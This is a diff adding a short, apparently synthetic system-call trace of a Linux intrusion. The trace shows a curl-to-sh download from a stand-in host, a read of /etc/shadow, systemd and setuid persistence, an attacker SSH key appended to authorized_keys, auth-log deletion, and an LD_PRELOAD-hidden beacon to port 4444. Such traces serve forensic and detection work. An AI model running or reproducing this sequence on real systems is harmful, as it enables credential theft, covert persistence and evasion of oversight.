@@ -1,0 +1,16 @@
+7001 1700000100.100000 execve("/bin/sh", ["/bin/sh", "-c", "curl -s http://203.0.113.9/stage2 | sh"], 0x7ffd3a1b2c30) = 0
+7001 1700000100.200000 openat(AT_FDCWD, "/etc/shadow", O_RDONLY) = 3</etc/shadow>
+7001 1700000100.300000 read(3</etc/shadow>, "root:$6$q1w2e3r4$examplehash:19000:0:99999:7:::", 4096) = 58
+7001 1700000100.400000 close(3) = 0
+7001 1700000101.000000 openat(AT_FDCWD, "/etc/systemd/system/updater.service", O_WRONLY|O_CREAT|O_TRUNC, 0644) = 4</etc/systemd/system/updater.service>
+7001 1700000101.100000 write(4</etc/systemd/system/updater.service>, "[Service]\nExecStart=/tmp/.updater\n", 34) = 34
+7001 1700000101.200000 close(4) = 0
+7001 1700000101.300000 chmod("/tmp/.updater", 04755) = 0
+7001 1700000102.000000 openat(AT_FDCWD, "/home/deploy/.ssh/authorized_keys", O_WRONLY|O_APPEND) = 5</home/deploy/.ssh/authorized_keys>
+7001 1700000102.100000 write(5</home/deploy/.ssh/authorized_keys>, "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIexample attacker@host", 62) = 62
+7001 1700000102.200000 close(5) = 0
+7001 1700000103.000000 execve("/usr/bin/systemctl", ["systemctl", "enable", "updater.service"], 0x7ffd3a1b2c30) = 0
+7001 1700000104.000000 unlink("/var/log/auth.log") = 0
+7001 1700000105.000000 execve("/usr/bin/curl", ["curl", "http://203.0.113.9/beacon"], ["PATH=/usr/bin", "LD_PRELOAD=/tmp/.hide.so"]) = 0
+7001 1700000105.100000 connect(3, {sa_family=AF_INET, sin_port=htons(4444), sin_addr=inet_addr("203.0.113.9")}, 16) = 0
+7001 1700000105.200000 close(3) = 0
